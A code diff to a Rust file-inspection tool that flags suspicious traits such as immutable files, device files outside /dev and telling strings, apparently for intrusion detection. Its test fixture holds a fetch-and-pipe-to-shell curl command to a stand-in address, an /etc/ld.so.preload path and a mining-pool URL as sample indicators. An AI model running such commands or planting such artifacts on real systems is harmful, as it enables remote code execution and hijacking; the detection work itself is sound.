@@ -359,11 +359,9 @@ pub fn examine(ctx: &Ctx, path: &str) -> Result<Facts, String> {
     let t = m.file_type();
     if t.is_file() {
         let h = hash::open_quietly(&real).map_err(|e| crate::util::unreadable(path, &e))?;
-        if let Some((immutable, append)) = attributes(&h) {
-            if immutable || append {
-                f.rights.push(("Attributes".into(), if immutable { "immutable (chattr +i): not even root can change it before that is taken off" } else { "append only (chattr +a)" }.into()));
-                f.notes.push(Note { level: Level::Review, what: if immutable { "it is marked immutable" } else { "it is marked append only" }.into(), why: "administrators protect files this way, and intruders theirs against being removed (T1222.002)".into() });
-            }
+        if let Some((immutable, _)) = attributes(&h).filter(|(i, a)| *i || *a) {
+            f.rights.push(("Attributes".into(), if immutable { "immutable (chattr +i): not even root can change it before that is taken off" } else { "append only (chattr +a)" }.into()));
+            f.notes.push(Note { level: Level::Review, what: if immutable { "it is marked immutable" } else { "it is marked append only" }.into(), why: "administrators protect files this way, and intruders theirs against being removed (T1222.002)".into() });
         }
         let mut data: Vec<u8> = Vec::new();
         let mut h = h;
@@ -376,10 +374,8 @@ pub fn examine(ctx: &Ctx, path: &str) -> Result<Facts, String> {
     } else if t.is_symlink() {
         let to = std::fs::read_link(&real).map(|p| p.to_string_lossy().into_owned()).unwrap_or_default();
         f.notes.push(Note { level: Level::Info, what: format!("a link to {}", sanitize(&to)), why: "examine that file for its content".into() });
-    } else if t.is_char_device() || t.is_block_device() {
-        if !path.starts_with("/dev/") {
-            f.notes.push(Note { level: Level::Review, what: "a device file outside /dev".into(), why: "a way around the rights on the real one, or a hiding place (T1564)".into() });
-        }
+    } else if (t.is_char_device() || t.is_block_device()) && !path.starts_with("/dev/") {
+        f.notes.push(Note { level: Level::Review, what: "a device file outside /dev".into(), why: "a way around the rights on the real one, or a hiding place (T1564)".into() });
     }
     let temporary = ["/tmp/", "/var/tmp/", "/dev/shm/"].iter().any(|d| path.starts_with(d));
     let name = path.rsplit('/').next().unwrap_or("");
@@ -511,7 +507,7 @@ mod tests {
 
     #[test]
     fn strings_that_tell() {
-        let b = b"\0\0curl -s http://203.0.113.9:8080/x.sh | sh\0\0GLIBC_2.2.5\0/etc/ld.so.preload\0http://203.0.113.9:8080/y\0127.0.0.1\0stratum+tcp://pool.example:3333\x01";
+        let b = b"\0\0curl -s http://203.0.113.9:8080/x.sh | sh\0\0GLIBC_2.2.5\0/etc/ld.so.preload\0http://203.0.113.9:8080/y\x00127.0.0.1\0stratum+tcp://pool.example:3333\x01";
         let t = telling(b);
         let has = |w: &str, s: &str| t.iter().any(|(a, b)| a.contains(w) && b.contains(s));
         assert!(has("an address", "http://203.0.113.9:8080/x.sh") && has("T1574.006", "/etc/ld.so.preload") && has("T1496.001", "stratum+tcp"), "{t:?}");
